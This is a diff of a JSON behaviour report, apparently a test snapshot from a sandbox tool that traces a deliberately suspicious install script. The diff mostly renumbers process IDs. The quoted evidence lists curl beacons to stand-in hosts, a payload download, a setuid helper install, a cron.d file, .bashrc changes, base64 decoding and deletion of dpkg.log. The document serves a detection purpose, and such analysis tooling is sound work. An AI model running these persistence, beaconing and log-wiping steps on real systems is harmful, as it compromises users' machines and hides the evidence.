@@ -10,17 +10,17 @@
  },
  "environment": {
   "arch": "x86_64",
-  "image": "/home/bigo/github/unpipe/dist/debianamd64.erofs",
+  "image": "unpipe-x86_64-24ee8161aa22365b",
   "user": "user"
  },
  "run": {
-  "durationMs": 2245,
+  "durationMs": 2614,
   "exitCode": 0,
   "timedOut": false,
   "leftovers": [
    {
-    "pid": 272,
-    "ppid": 250,
+    "pid": 268,
+    "ppid": 246,
     "exe": "/usr/bin/dash",
     "execs": [
      {
@@ -45,8 +45,8 @@
     ]
    },
    {
-    "pid": 273,
-    "ppid": 272,
+    "pid": 269,
+    "ppid": 268,
     "exe": "/usr/bin/sleep",
     "execs": [
      {
@@ -67,8 +67,8 @@
  },
  "processes": [
   {
-   "pid": 250,
-   "ppid": 249,
+   "pid": 246,
+   "ppid": 245,
    "exe": "/usr/bin/dash",
    "execs": [
     {
@@ -84,8 +84,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 251,
-   "ppid": 250,
+   "pid": 247,
+   "ppid": 246,
    "exe": "/usr/bin/curl",
    "execs": [
     {
@@ -103,8 +103,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 253,
-   "ppid": 250,
+   "pid": 249,
+   "ppid": 246,
    "exe": "/usr/bin/curl",
    "execs": [
     {
@@ -122,8 +122,8 @@
    "exit": "exit 6"
   },
   {
-   "pid": 255,
-   "ppid": 250,
+   "pid": 251,
+   "ppid": 246,
    "exe": "/usr/bin/curl",
    "execs": [
     {
@@ -141,8 +141,8 @@
    "exit": "exit 7"
   },
   {
-   "pid": 256,
-   "ppid": 250,
+   "pid": 252,
+   "ppid": 246,
    "exe": "/usr/bin/sudo",
    "execs": [
     {
@@ -161,8 +161,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 257,
-   "ppid": 256,
+   "pid": 253,
+   "ppid": 252,
    "exe": "/usr/sbin/unix_chkpwd",
    "execs": [
     {
@@ -178,8 +178,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 258,
-   "ppid": 256,
+   "pid": 254,
+   "ppid": 252,
    "exe": "/usr/bin/install",
    "execs": [
     {
@@ -197,8 +197,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 259,
-   "ppid": 250,
+   "pid": 255,
+   "ppid": 246,
    "exe": "/usr/bin/sudo",
    "execs": [
     {
@@ -208,6 +208,57 @@
       "mkdir",
       "-p",
       "/etc/cron.d"
+     ],
+     "isa": "x86-64"
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 256,
+   "ppid": 255,
+   "exe": "/usr/sbin/unix_chkpwd",
+   "execs": [
+    {
+     "exe": "/usr/sbin/unix_chkpwd",
+     "argv": [
+      "/usr/sbin/unix_chkpwd",
+      "user",
+      "chkexpiry"
+     ],
+     "isa": "x86-64"
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 257,
+   "ppid": 255,
+   "exe": "/usr/bin/mkdir",
+   "execs": [
+    {
+     "exe": "/usr/bin/mkdir",
+     "argv": [
+      "mkdir",
+      "-p",
+      "/etc/cron.d"
+     ],
+     "isa": "x86-64"
+    }
+   ],
+   "exit": "exit 0"
+  },
+  {
+   "pid": 259,
+   "ppid": 246,
+   "exe": "/usr/bin/sudo",
+   "execs": [
+    {
+     "exe": "/usr/bin/sudo",
+     "argv": [
+      "sudo",
+      "tee",
+      "/etc/cron.d/sketchy"
      ],
      "isa": "x86-64"
     }
@@ -234,57 +285,6 @@
   {
    "pid": 261,
    "ppid": 259,
-   "exe": "/usr/bin/mkdir",
-   "execs": [
-    {
-     "exe": "/usr/bin/mkdir",
-     "argv": [
-      "mkdir",
-      "-p",
-      "/etc/cron.d"
-     ],
-     "isa": "x86-64"
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 263,
-   "ppid": 250,
-   "exe": "/usr/bin/sudo",
-   "execs": [
-    {
-     "exe": "/usr/bin/sudo",
-     "argv": [
-      "sudo",
-      "tee",
-      "/etc/cron.d/sketchy"
-     ],
-     "isa": "x86-64"
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 264,
-   "ppid": 263,
-   "exe": "/usr/sbin/unix_chkpwd",
-   "execs": [
-    {
-     "exe": "/usr/sbin/unix_chkpwd",
-     "argv": [
-      "/usr/sbin/unix_chkpwd",
-      "user",
-      "chkexpiry"
-     ],
-     "isa": "x86-64"
-    }
-   ],
-   "exit": "exit 0"
-  },
-  {
-   "pid": 265,
-   "ppid": 263,
    "exe": "/usr/bin/tee",
    "execs": [
     {
@@ -299,8 +299,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 267,
-   "ppid": 250,
+   "pid": 263,
+   "ppid": 246,
    "exe": "/usr/bin/base64",
    "execs": [
     {
@@ -315,8 +315,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 268,
-   "ppid": 250,
+   "pid": 264,
+   "ppid": 246,
    "exe": "/usr/bin/rm",
    "execs": [
     {
@@ -332,8 +332,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 269,
-   "ppid": 250,
+   "pid": 265,
+   "ppid": 246,
    "exe": "/usr/bin/sudo",
    "execs": [
     {
@@ -350,8 +350,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 270,
-   "ppid": 269,
+   "pid": 266,
+   "ppid": 265,
    "exe": "/usr/sbin/unix_chkpwd",
    "execs": [
     {
@@ -367,8 +367,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 271,
-   "ppid": 269,
+   "pid": 267,
+   "ppid": 265,
    "exe": "/usr/bin/rm",
    "execs": [
     {
@@ -384,8 +384,8 @@
    "exit": "exit 0"
   },
   {
-   "pid": 272,
-   "ppid": 250,
+   "pid": 268,
+   "ppid": 246,
    "exe": "/usr/bin/dash",
    "execs": [
     {
@@ -410,8 +410,8 @@
    ]
   },
   {
-   "pid": 273,
-   "ppid": 272,
+   "pid": 269,
+   "ppid": 268,
    "exe": "/usr/bin/sleep",
    "execs": [
     {
@@ -435,7 +435,7 @@
     "mode": "755",
     "size": 4096,
     "uid": 0,
-    "by": "mkdir (pid 261)"
+    "by": "mkdir (pid 257)"
    },
    {
     "path": "/etc/cron.d/sketchy",
@@ -446,7 +446,7 @@
     "size": 47,
     "uid": 0,
     "sha256": "530be4a039cc080526c3e387a47f957e12d3164077f5667bab3e711789678c3e",
-    "by": "tee (pid 265)"
+    "by": "tee (pid 261)"
    },
    {
     "path": "/usr/local/bin/sketchy-helper",
@@ -457,28 +457,10 @@
     "size": 43432,
     "uid": 0,
     "sha256": "b381cc8c55ec524b9fa92897f0882e855357468b4a763519cec47e05994d61ff",
-    "by": "install (pid 258)"
+    "by": "install (pid 254)"
    }
   ],
   "modified": [
-   {
-    "path": "/home",
-    "content": false,
-    "trusted": true,
-    "type": "d",
-    "mode": "755",
-    "size": 4096,
-    "uid": 0
-   },
-   {
-    "path": "/home/user",
-    "content": false,
-    "trusted": true,
-    "type": "d",
-    "mode": "700",
-    "size": 4096,
-    "uid": 1000
-   },
    {
     "path": "/home/user/.bashrc",
     "content": true,
@@ -488,22 +470,13 @@
     "size": 3545,
     "uid": 1000,
     "sha256": "8d0ca5c3da947ce5a8efcf180758016dafde4595c00c3b43c8103c11117973fc",
-    "by": "dash (pid 250)"
-   },
-   {
-    "path": "/usr/local/bin",
-    "content": false,
-    "trusted": true,
-    "type": "d",
-    "mode": "755",
-    "size": 4096,
-    "uid": 0
+    "by": "dash (pid 246)"
    }
   ],
   "deleted": [
    {
     "path": "/var/log/dpkg.log",
-    "by": "rm (pid 271)"
+    "by": "rm (pid 267)"
    }
   ],
   "transient": [
@@ -515,7 +488,7 @@
    {
     "name": "github.com",
     "addresses": [
-     "140.82.121.3"
+     "140.82.121.4"
     ]
    },
    {
@@ -526,7 +499,7 @@
   "connections": [
    {
     "transport": "tcp",
-    "host": "140.82.121.3",
+    "host": "140.82.121.4",
     "port": 443,
     "dnsName": "github.com",
     "name": "github.com",
@@ -606,12 +579,12 @@
    "explain": "Programs still running after the script ended: daemons it started, or something left behind on purpose.",
    "evidence": [
     {
-     "text": "/usr/bin/dash (pid 272)",
-     "pid": 272
+     "text": "/usr/bin/dash (pid 268)",
+     "pid": 268
     },
     {
-     "text": "/usr/bin/sleep (pid 273)",
-     "pid": 273
+     "text": "/usr/bin/sleep (pid 269)",
+     "pid": 269
     }
    ]
   },
@@ -637,19 +610,19 @@
    "evidence": [
     {
      "text": "sudo install -m 4755 /bin/true /usr/local/bin/sketchy-helper",
-     "pid": 256
+     "pid": 252
     },
     {
      "text": "sudo mkdir -p /etc/cron.d",
-     "pid": 259
+     "pid": 255
     },
     {
      "text": "sudo tee /etc/cron.d/sketchy",
-     "pid": 263
+     "pid": 259
     },
     {
      "text": "sudo rm -f /var/log/dpkg.log",
-     "pid": 269
+     "pid": 265
     }
    ]
   },
@@ -662,7 +635,7 @@
    "evidence": [
     {
      "text": "base64 -d",
-     "pid": 267
+     "pid": 263
     }
    ]
   },
@@ -700,15 +673,15 @@
    "evidence": [
     {
      "text": "curl -fsSL -o /tmp/payload https://github.com/",
-     "pid": 251
+     "pid": 247
     },
     {
      "text": "curl -fsS --max-time 5 https://telemetry.sketchy.example/ping",
-     "pid": 253
+     "pid": 249
     },
     {
      "text": "curl -fsS --max-time 5 http://203.0.113.7:8080/beacon",
-     "pid": 255
+     "pid": 251
     }
    ]
   }
